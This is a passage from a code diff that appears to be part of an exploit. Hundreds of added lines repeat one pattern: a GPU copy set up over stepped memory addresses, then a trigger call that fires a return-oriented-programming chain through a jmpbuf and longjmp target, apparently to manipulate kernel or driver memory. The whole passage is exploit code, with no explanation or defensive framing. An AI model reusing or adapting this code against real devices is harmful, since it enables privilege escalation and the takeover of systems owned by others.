+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x6e8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x6ec000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x6f0000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x6f4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x6f8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x6fc000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x700000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x704000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x708000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x70c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x710000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x714000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x718000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x71c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x720000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x724000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x728000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x72c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x730000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x734000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x738000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x73c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x740000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x744000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x748000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x74c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x750000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x754000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x758000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x75c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x760000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x764000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x768000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x76c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x770000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x774000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x778000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x77c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x780000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x784000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x788000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x78c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x790000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x794000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x798000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x79c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7a0000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7a4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7a8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7ac000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7b0000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7b4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7b8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7bc000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7c0000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7c4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7c8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7cc000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7d0000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7d4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7d8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7dc000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7e0000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7e4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7e8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7ec000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7f0000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7f4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7f8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12v_va + 0x7fc000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x300000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x304000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x308000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x30c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x310000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x314000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x318000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x31c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x320000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x324000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x328000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x32c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x330000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x334000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x338000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x33c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x340000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x344000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x348000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x34c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x350000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x354000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x358000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x35c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x360000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x364000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x368000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x36c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x370000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x374000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x378000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x37c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x380000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x384000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x388000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x38c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x390000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x394000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x398000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x39c000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3a0000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3a4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3a8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3ac000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3b0000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3b4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3b8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3bc000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3c0000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3c4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3c8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3cc000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3d0000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3d4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3d8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3dc000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3e0000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3e4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3e8000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3ec000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    p12_setup_gpu_copy(p12fdV2_va + 0x3f0000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
